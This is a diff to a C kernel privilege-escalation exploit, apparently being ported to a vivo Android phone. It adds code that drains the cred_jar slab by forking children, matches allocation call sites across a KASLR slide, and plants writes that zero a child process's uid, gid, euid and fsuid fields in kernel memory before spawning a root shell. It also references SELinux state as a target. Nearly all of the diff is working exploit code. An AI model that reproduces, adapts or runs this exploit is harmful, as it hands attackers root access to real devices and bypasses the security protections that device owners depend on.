@@ -55,7 +55,18 @@
 #include <sched.h>
 #include <signal.h>
 #include <stdint.h>
-#include <stdatomic.h>
+/* zig cc for the musl target does not ship clang's resource headers, so
+ * stdatomic.h is missing.  The code only needs load/store/fetch_add. */
+#if defined(__has_include)
+#  if __has_include(<stdatomic.h>)
+#    include <stdatomic.h>
+#  else
+#    define _Atomic volatile
+#    define atomic_load(p) __atomic_load_n((p), __ATOMIC_SEQ_CST)
+#    define atomic_store(p, v) __atomic_store_n((p), (v), __ATOMIC_SEQ_CST)
+#    define atomic_fetch_add(p, v) __atomic_fetch_add((p), (v), __ATOMIC_SEQ_CST)
+#  endif
+#endif
 #include <time.h>
 #include <pthread.h>
 #include <sys/mman.h>
@@ -942,6 +953,37 @@ static int proc_uid(pid_t pid)
     return atoi(p);
 }
 
+static int proc_uid_at(pid_t pid, int idx)
+{
+    char path[64], buf[512];
+    int fd, n, i;
+    char *p;
+
+    snprintf(path, sizeof(path), "/proc/%d/status", (int)pid);
+    fd = open(path, O_RDONLY);
+    if (fd < 0)
+        return -1;
+    n = (int)read(fd, buf, sizeof(buf) - 1);
+    close(fd);
+    if (n <= 0)
+        return -1;
+    buf[n] = 0;
+    p = strstr(buf, "\nUid:");
+    if (!p)
+        return -1;
+    p += 5;
+    for (i = 0; i < idx; i++)
+    {
+        while (*p == ' ' || *p == '\t')
+            p++;
+        while (*p && *p != ' ' && *p != '\t' && *p != '\n')
+            p++;
+    }
+    while (*p == ' ' || *p == '\t')
+        p++;
+    return atoi(p);
+}
+
 static int wr(const char *p, const char *s)
 {
     int fd = open(p, O_WRONLY);
@@ -1156,30 +1198,73 @@ static int pair_slab_pfn(const unsigned char *b, size_t n, int pid,
  *   kmem_cache_alloc: [i-4] pid, [i] site, [i+8] ptr, [i+16] req, [i+24] alloc
  *   mm_page_alloc/free: [i-8] type, [i-4] pid, [i] pfn, [i+8] order
  */
+static unsigned long long g_timer_site_rt;   /* runtime timer call site */
+static unsigned long long g_cred_site_rt;    /* runtime cred call site  */
+
+static int site_congruent(unsigned long long site, unsigned long long st);
+
 static int scan_timer_allocs(const unsigned char *b, size_t n, int pid,
                              unsigned long long *out, int max,
                              unsigned long long *first_site)
 {
+    enum { MAXS = 32 };
+    unsigned long long sites[MAXS];
+    int counts[MAXS], ns = 0;
     int cnt = 0;
 
     for (size_t i = 8; i + 40 <= n; i += 4)
     {
-        unsigned long long site, ptr;
+        unsigned long long site, ptr, rq, al;
+        int k;
 
         if (u32(b, i - 4) != (unsigned)pid)
             continue;
         site = u64(b, i);
-        if ((site & 0x1fffffULL) != TIMER_SITE_LOW21)
+        if (g_timer_site_rt)
+        {
+            if (site != g_timer_site_rt)
+                continue;
+        }
+        else if (!site_congruent(site, STATIC_TIMER_SITE))
             continue;
         ptr = u64(b, i + 8);
-        if (u64(b, i + ALLOC_REQ_OFF) != TIMER_ALLOC ||
-            u64(b, i + ALLOC_REQ_OFF + 8) != TIMER_ALLOC ||
-            !is_kernel_ptr(ptr))
+        rq = u64(b, i + ALLOC_REQ_OFF);
+        al = u64(b, i + ALLOC_REQ_OFF + 8);
+        /*
+         * vivo port: the slab slot size is not always the struct size, so
+         * the upstream "both fields must equal TIMER_ALLOC" test rejects
+         * every record.  Accept a match on either field.
+         */
+        if ((rq != TIMER_ALLOC && al != TIMER_ALLOC) || !is_kernel_ptr(ptr))
             continue;
-        if (!cnt && first_site)
-            *first_site = site;
+        for (k = 0; k < ns; k++)
+            if (sites[k] == site)
+            {
+                counts[k]++;
+                break;
+            }
+        if (k == ns && ns < MAXS)
+        {
+            sites[ns] = site;
+            counts[ns] = 1;
+            ns++;
+        }
         if (cnt < max)
             out[cnt++] = ptr;
+    }
+    if (first_site)
+    {
+        if (g_timer_site_rt)
+            *first_site = g_timer_site_rt;
+        else if (ns)
+        {
+            int bi = 0;
+
+            for (int k = 1; k < ns; k++)
+                if (counts[k] > counts[bi])
+                    bi = k;
+            *first_site = sites[bi];
+        }
     }
     return cnt;
 }
@@ -1283,6 +1368,101 @@ static void explain_timer_scan(const unsigned char *b, size_t n, int pid)
  */
 #define CRED_SITE_LOW21 0xe9624ULL
 
+/*
+ * vivo port: call-site matching.
+ *
+ * The upstream filters call sites by their low 21 bits and documents that
+ * this only works because "the 2 MB-aligned KASLR slide does not change"
+ * low21 (docs/porting.md).  vivo's slide is 0x262640000, only 256 KB
+ * aligned, so the low21 of the runtime site never equals the low21 of the
+ * static site and every site filter rejects everything.
+ *
+ * Fix: compare the full runtime address.  Once calibration has produced a
+ * slide, the runtime site is exactly static_site + slide, so an equality
+ * test is exact and slide independent.  During the bootstrap pass (no slide
+ * yet) accept any site congruent to the static address modulo one page.
+ *
+ * prepare_creds() calls the out-of-line kmem_cache_alloc() at
+ * 0xffffffc0080e9620, so every cred allocation this kernel makes - fork,
+ * exec, setuid, keyctl - carries call_site = 0xffffffc0080e9624.
+ */
+#define CRED_SITE_STATIC 0xffffffc0080e9624ULL
+
+
+
+/*
+ * vivo port: warm-cache drain for cred_jar.
+ *
+ * This kernel only records a slab allocation when the object comes from a
+ * fresh slab, so a cache that still has free objects (cred_jar always does
+ * on a running system) produces no record at all.  Fork a batch of children
+ * that stay alive: each one owns a cred, which empties cred_jar's free
+ * list, so the next cred allocation has to take a new slab and is recorded.
+ */
+#define DRAIN_MAX 192
+static pid_t g_drain_pids[DRAIN_MAX];
+static int g_drain_n;
+
+static void drain_kill(void)
+{
+    for (int i = 0; i < g_drain_n; i++)
+    {
+        kill(g_drain_pids[i], SIGKILL);
+        waitpid(g_drain_pids[i], NULL, 0);
+    }
+    g_drain_n = 0;
+}
+
+static int drain_cred_cache(int want)
+{
+    int made = 0;
+
+    drain_kill();
+    for (int i = 0; i < want && g_drain_n < DRAIN_MAX; i++)
+    {
+        pid_t k = fork();
+
+        if (k < 0)
+            break;
+        if (k == 0)
+        {
+            for (;;)
+                pause();
+            _exit(0);
+        }
+        g_drain_pids[g_drain_n++] = k;
+        made++;
+    }
+    logf("[cred] drained cred_jar with %d live children\n", made);
+    return made;
+}
+
+/*
+ * vivo port: force one cred allocation in our own context as a probe.
+ *
+ * setuid(0) fails with EPERM for the shell user, but the kernel allocates
+ * the replacement cred before it checks permissions, so this produces a
+ * cred_jar allocation with our pid and the prepare_creds() call site.  It
+ * tells us whether cred allocations are recorded at all, with which sizes
+ * and at which site - without touching any kernel memory.
+ */
+static void probe_cred_alloc(void)
+{
+    long r;
+
+    errno = 0;
+    r = syscall(SYS_setuid, 0);
+    logf("[cred] probe setuid(0)=%ld errno=%d (forces one cred alloc)\n",
+         r, r < 0 ? errno : 0);
+}
+
+static int site_congruent(unsigned long long site, unsigned long long st)
+{
+    if (site < st)
+        return 0;
+    return ((site - st) & 0xfffULL) == 0;
+}
+
 static int scan_cred_allocs(const unsigned char *b, size_t n, int pid,
                             unsigned long long *site_out,
                             unsigned long long *ptr_out)
@@ -1305,10 +1485,25 @@ static int scan_cred_allocs(const unsigned char *b, size_t n, int pid,
          */
         if (!is_kernel_ptr(ptr) ||
             !((rq == CRED_REQ && al == CRED_ALLOC) ||
-              (rq == CRED_ALLOC && al == CRED_REQ)))
+              (rq == CRED_ALLOC && al == CRED_REQ) ||
+              (rq == CRED_REQ && al == CRED_REQ) ||
+              (rq == CRED_ALLOC && al == CRED_ALLOC)))
             continue;
         site = u64(b, i - 8);
         if (!is_kernel_ptr(site))
+            continue;
+        /*
+         * vivo port: the cred allocation is only recorded when the object
+         * comes from a fresh slab, so the call site has to be the one in
+         * prepare_creds().  Match it exactly once the slide is known, and
+         * by page congruence before that.
+         */
+        if (g_cred_site_rt)
+        {
+            if (site != g_cred_site_rt)
+                continue;
+        }
+        else if (!site_congruent(site, CRED_SITE_STATIC))
             continue;
         if (!found)
         {
@@ -1943,7 +2138,15 @@ static unsigned long long calibrate_base(unsigned char *raw)
          * authoritative per write; this is only the pre-plant value.
          */
         if (site0)
+        {
             g_slide = site0 - STATIC_TIMER_SITE;
+    g_timer_site_rt = STATIC_TIMER_SITE + g_slide;
+    g_cred_site_rt = CRED_SITE_STATIC + g_slide;
+            g_timer_site_rt = STATIC_TIMER_SITE + g_slide;
+            g_cred_site_rt = CRED_SITE_STATIC + g_slide;
+            logf("[+] runtime sites: timer=%#llx cred=%#llx (slide=%#llx)\n",
+                 g_timer_site_rt, g_cred_site_rt, g_slide);
+        }
         return best;
     }
 }
@@ -3007,6 +3210,8 @@ static void run_plant(unsigned long long target, int tag, int mode,
     }
     slab_pfn = pfn & ~((1ULL << SLAB_ORDER) - 1);
     g_slide = site0 - STATIC_TIMER_SITE;
+    g_timer_site_rt = STATIC_TIMER_SITE + g_slide;
+    g_cred_site_rt = CRED_SITE_STATIC + g_slide;
     if (g_selinux_target)
         target = SELINUX_STATE_STATIC + g_slide - 7;
 
@@ -3264,6 +3469,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
                now > slab_base - 2000 && now_ms() - t0 < 30000)
         {
             /* 200ms polling added up to seconds of latency before the burst. */
+        probe_cred_alloc();
             usleep(20000);
             now = slab_active();
         }
@@ -3471,6 +3677,7 @@ static unsigned long long leak_cred(unsigned char *raw,
          * Start tracing before fork so copy_process()'s task_struct
          * allocation is in the buffer.  The exec cred allocation follows.
          */
+        drain_cred_cache(DRAIN_MAX);
         trace_start();
         p = fork();
         if (p == 0)
@@ -3578,6 +3785,7 @@ static unsigned long long leak_cred(unsigned char *raw,
                 *out_go = go[1];
                 *out_st = st[0];
                 *task_out = task;
+                drain_kill();
                 return R;
             }
         }
@@ -3640,7 +3848,8 @@ static int wait_child_main(const char *mode, int samsung)
     rep.magic = CHILD_MAGIC;
     rep.uid = (int)syscall(SYS_getuid);
     rep.euid = (int)syscall(SYS_geteuid);
-    logf("[child] woke uid=%d euid=%d mode=%s\n", rep.uid, rep.euid, mode);
+    logf("[child] woke uid=%d euid=%d mode=%s sb=0x%x\n", rep.uid, rep.euid,
+         mode, (unsigned)syscall(SYS_prctl, 28, 0, 0, 0, 0));
 
     if (!strcmp(mode, "fake"))
     {
@@ -3769,7 +3978,9 @@ static int wait_child_main(const char *mode, int samsung)
         if (!strcmp(mode, "shell"))
         {
             char *const av[] = {(char *)"sh", (char *)"-c",
-                                (char *)"id; echo ROOT_SHELL_OK; exec sh -i",
+                                (char *)"id; grep -E 'Uid|Gid|Cap' /proc/self/status; "
+                                        "cat /proc/self/attr/current; "
+                                        "echo ROOT_SHELL_OK; exec sh -i",
                                 NULL};
 
             execve("/system/bin/sh", av, envp);
@@ -4083,40 +4294,52 @@ int main(int argc, char **argv)
 
     if (!g_fake_stage)
     {
-        struct plant_res r;
-        int landed = 0;
+        /*
+         * vivo 6.1: setuid(0) killed the child inside the kernel.  With
+         * only uid patched to 0, old and new cred still differ in
+         * euid/egid/fsuid/fsgid, so __sys_setuid() runs the LSM
+         * transition and commit_creds() takes the set_dumpable()/
+         * key_fsuid_changed() path -- the child never comes back.
+         *
+         * Zero the whole uid/gid block first: uid, gid, suid, sgid,
+         * euid, egid, fsuid, fsgid (cred+0x04 .. cred+0x24) with four
+         * 8-byte plants.  After that setresgid(0) and setuid(0) are true
+         * no-ops: no permission check, no LSM transition, no kill.
+         */
+        static const unsigned long long zoff[4] = {0, 8, 16, 24};
+        static const char *zname[4] = {"uid_gid", "suid_sgid", "euid_egid",
+                                       "fsuid_fsgid"};
+        /* /proc/<pid>/status "Uid:" order: real, effective, saved, fs */
+        static const int zidx[4] = {0, 2, 1, 3};
 
-        for (int a = 0; a < 6 && !landed; a++)
+        for (int i = 0; i < 4; i++)
         {
-            int uid;
+            int landed = 0;
 
-            memset(&r, 0, sizeof(r));
-            logf("[+] plant attempt %d/6\n", a + 1);
-            /* Same reason as the permissive path: each attempt needs empty
-             * queues, otherwise phase 1 fills them and the burst is all
-             * EAGAIN. */
-            pool_reset();
-            run_plant(R + CRED_UID_OFF, 1, 0, &r, raw);
-            if (!r.ok)
-                continue;
-            /*
-             * run_plant() only proves that the victim slab was reclaimed and
-             * the target reaped; it cannot prove the stale rb_erase ran on
-             * the payload.  If the free lands after the phase-1 burst, the
-             * page is reclaimed again after the zombie, i.e. after the
-             * erase already passed.  The child's uid is the ground truth,
-             * so retry the whole plant until the write actually lands.
-             */
-            uid = proc_uid(C);
-            if (uid == 0)
+            for (int a = 0; a < 5 && !landed; a++)
             {
-                landed = 1;
-                break;
+                struct plant_res r;
+
+                memset(&r, 0, sizeof(r));
+                logf("[+] plant %d/4 %s attempt %d/5 target=%#llx\n", i + 1,
+                     zname[i], a + 1, R + CRED_UID_OFF + zoff[i]);
+                pool_reset();
+                run_plant(R + CRED_UID_OFF + zoff[i], 1, 0, &r, raw);
+                if (!r.ok)
+                    continue;
+                /* the child's own Uid line is the ground truth */
+                if (proc_uid_at(C, zidx[i]) == 0)
+                {
+                    landed = 1;
+                    break;
+                }
+                logf("[!] %s not zero yet (uid[%d]=%d); retrying\n",
+                     zname[i], zidx[i], proc_uid_at(C, zidx[i]));
             }
-            logf("[!] plant %d left child uid=%d; retrying\n", a + 1, uid);
+            if (!landed)
+                park_forever("uid block zeroing failed");
+            logf("[+] %s zeroed\n", zname[i]);
         }
-        if (!landed)
-            park_forever("no successful plant");
     }
     else
     {
